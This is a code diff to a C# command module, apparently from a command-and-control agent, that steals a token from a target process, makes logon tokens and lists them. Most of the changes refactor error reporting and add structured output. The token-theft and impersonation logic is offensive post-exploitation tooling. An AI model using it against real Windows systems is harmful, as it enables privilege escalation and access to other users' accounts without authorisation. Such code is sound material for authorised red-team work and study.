@@ -25,8 +25,14 @@ namespace Agent
             this.tokenManager = tokenManager;
         }
 
-        public async Task Execute(ServerJob job)
+        public Task Execute(ServerJob job)
         {
+            if (!OperatingSystem.IsWindows())
+            {
+                messageManager.WriteError(job.task.id, "Token operations are only supported on Windows.", "unsupported_platform");
+                return Task.CompletedTask;
+            }
+
             Dictionary<string, string> args = Misc.ConvertJsonStringToDict(job.task.parameters);
             List<string> funcs = new List<string>()
             {
@@ -35,25 +41,19 @@ namespace Agent
                 "dte",
             };
 
-            if(!Resolver.TryResolveFuncs(funcs, "aa32", out var err))
+            if (!Resolver.TryResolveFuncs(funcs, "aa32", out var err))
             {
-                messageManager.WriteLine(err, job.task.id, true, "error");
-                return;
+                messageManager.WriteError(job.task.id, err ?? "Failed to resolve advapi32 functions.", "resolver_error");
+                return Task.CompletedTask;
             }
 
             if (!args.TryGetValue("action", out var action) || string.IsNullOrWhiteSpace(action))
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = "Failed: No action specified.",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
-                return;
+                messageManager.WriteError(job.task.id, "Failed: No action specified.", "invalid_arguments");
+                return Task.CompletedTask;
             }
 
-            switch (action.ToLower())
+            switch (action.ToLowerInvariant())
             {
                 case "steal":
                     StealToken(job, args);
@@ -62,18 +62,30 @@ namespace Agent
                     MakeToken(job);
                     break;
                 case "list":
-                    messageManager.AddTaskResponse(tokenManager.List(job));
+                    ListTokens(job);
                     break;
                 default:
-                    messageManager.AddTaskResponse(new TaskResponse()
-                    {
-                        user_output = "Failed: Invalid action specified.",
-                        status = "error",
-                        completed = true,
-                        task_id = job.task.id,
-                    }.ToJson());
+                    messageManager.WriteError(job.task.id, "Failed: Invalid action specified.", "invalid_action");
                     break;
             }
+
+            return Task.CompletedTask;
+        }
+
+        private void ListTokens(ServerJob job)
+        {
+            string listResponse = tokenManager.List(job);
+            if (string.IsNullOrWhiteSpace(listResponse))
+            {
+                messageManager.WriteJson(
+                    job.task.id,
+                    new List<TokenListItemOutput>(),
+                    StructuredOutputJsonContext.Default.ListTokenListItemOutput);
+                return;
+            }
+
+            messageManager.AddTaskResponse(listResponse);
+            messageManager.CompleteJob(job.task.id);
         }
         [System.Runtime.Versioning.SupportedOSPlatform("windows")]
         private void MakeToken(ServerJob job)
@@ -85,25 +97,13 @@ namespace Agent
             }
             catch (Exception e)
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = $"Failed to parse token options: {e.Message}",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, $"Failed to parse token options: {e.Message}", "invalid_arguments");
                 return;
             }
 
             if (tokenOptions is null)
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = "Failed: Invalid token options.",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, "Failed: Invalid token options.", "invalid_arguments");
                 return;
             }
 
@@ -120,30 +120,20 @@ namespace Agent
                     out hToken
                     ))
                 {
-                    messageManager.AddTaskResponse(new TaskResponse()
-                    {
-                        user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                        status = "error",
-                        completed = true,
-                        task_id = job.task.id,
-                    }.ToJson());
+                    messageManager.WriteError(job.task.id, $"Failed: {Marshal.GetLastWin32Error()}", "logon_user_error");
                     return;
                 }
 
-                var response = this.tokenManager.AddToken(hToken, tokenOptions, job.task.id);
-                ownershipTransferred = true;
-                messageManager.AddTaskResponse(response.ToJson());
+                TokenTaskResponse response = this.tokenManager.AddToken(hToken, tokenOptions, job.task.id);
+                ownershipTransferred = !string.Equals(response.status, "error", StringComparison.OrdinalIgnoreCase)
+                    && response.tokens is { Count: > 0 };
+                PopulateStructuredTokenOutput(response, "make", processId: 0);
+                messageManager.AddTaskResponse(response);
                 return;
             }
             catch (Exception e)
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = $"Failed: {e}",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, $"Failed: {e.Message}", "token_make_error");
             }
             finally
             {
@@ -158,25 +148,13 @@ namespace Agent
         {
             if (!args.TryGetValue("pid", out var pidStr) || string.IsNullOrWhiteSpace(pidStr))
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = "Failed: no pid specified.",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, "Failed: no pid specified.", "invalid_arguments");
                 return;
             }
 
             if (!int.TryParse(pidStr, out var pid))
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = $"Failed: invalid pid '{pidStr}'.",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, $"Failed: invalid pid '{pidStr}'.", "invalid_arguments");
                 return;
             }
 
@@ -196,13 +174,7 @@ namespace Agent
 
                 if (!result || hToken.IsInvalid)
                 {
-                    messageManager.AddTaskResponse(new TaskResponse()
-                    {
-                        user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                        status = "error",
-                        completed = true,
-                        task_id = job.task.id,
-                    }.ToJson());
+                    messageManager.WriteError(job.task.id, $"Failed: {Marshal.GetLastWin32Error()}", "open_process_token_error");
                     return;
                 }
 
@@ -213,22 +185,19 @@ namespace Agent
 
                 if (!result || dupHandle.IsInvalid)
                 {
-                    messageManager.AddTaskResponse(new TaskResponse()
-                    {
-                        user_output = $"Failed: {Marshal.GetLastWin32Error()}",
-                        status = "error",
-                        completed = true,
-                        task_id = job.task.id,
-                    }.ToJson());
+                    messageManager.WriteError(job.task.id, $"Failed: {Marshal.GetLastWin32Error()}", "duplicate_token_error");
                     return;
                 }
 
-                CreateToken tokenOptions = new CreateToken();
-                tokenOptions.name = $"Process {proc.Id} (Duplicated)";
-                tokenOptions.username = proc.Id.ToString();
-                tokenOptions.domain = "stolen";
-                var response = this.tokenManager.AddToken(dupHandle, tokenOptions, job.task.id);
-                dupOwnershipTransferred = true;
+                CreateToken tokenOptions = new CreateToken
+                {
+                    name = $"Process {proc.Id} (Duplicated)",
+                    username = proc.Id.ToString(),
+                    domain = "stolen",
+                };
+                TokenTaskResponse response = this.tokenManager.AddToken(dupHandle, tokenOptions, job.task.id);
+                dupOwnershipTransferred = !string.Equals(response.status, "error", StringComparison.OrdinalIgnoreCase)
+                    && response.tokens is { Count: > 0 };
 
                 var addedToken = response.tokens?.FirstOrDefault();
                 if (addedToken is not null)
@@ -236,17 +205,12 @@ namespace Agent
                     addedToken.process_id = proc.Id;
                 }
 
-                messageManager.AddTaskResponse(response.ToJson());
+                PopulateStructuredTokenOutput(response, "steal", processId: proc.Id);
+                messageManager.AddTaskResponse(response);
             }
             catch (Exception e)
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    user_output = $"Failed: {e}",
-                    status = "error",
-                    completed = true,
-                    task_id = job.task.id,
-                }.ToJson());
+                messageManager.WriteError(job.task.id, $"Failed: {e.Message}", "token_steal_error");
             }
             finally
             {
@@ -256,6 +220,32 @@ namespace Agent
                     dupHandle?.Dispose();
                 }
             }
+        }
+
+        private static void PopulateStructuredTokenOutput(TokenTaskResponse response, string action, int processId)
+        {
+            if (string.Equals(response.status, "error", StringComparison.OrdinalIgnoreCase))
+            {
+                return;
+            }
+
+            Token? addedToken = response.tokens?.FirstOrDefault();
+            if (addedToken is null)
+            {
+                return;
+            }
+
+            response.user_output = JsonSerializer.Serialize(
+                new TokenActionOutput
+                {
+                    Action = action,
+                    TokenId = addedToken.token_id,
+                    User = addedToken.user ?? string.Empty,
+                    Description = addedToken.description ?? string.Empty,
+                    ProcessId = processId != 0 ? processId : addedToken.process_id,
+                    Handle = addedToken.Handle,
+                },
+                StructuredOutputJsonContext.Default.TokenActionOutput);
         }
     }
 }
